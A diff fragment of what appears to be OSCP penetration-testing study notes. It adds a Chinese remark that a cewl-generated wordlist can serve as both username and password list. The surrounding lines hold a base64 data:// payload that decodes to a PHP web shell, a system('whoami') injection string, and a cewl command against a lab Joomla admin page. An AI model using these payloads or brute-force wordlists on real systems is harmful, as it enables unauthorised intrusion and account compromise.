@@ -162,7 +162,8 @@ data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 '+and+die(system("whoami"))+or+'
 ```
 
-### generate a password wordlist
+### generate a password wordlist 
+Note：生成的wordlist也可以同时作为username list和password list使用。
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-1914520712
 ```
 cewl http://192.168.190.79/joomla/administrator/ -d 4 -m 5 -w cewl2.txt
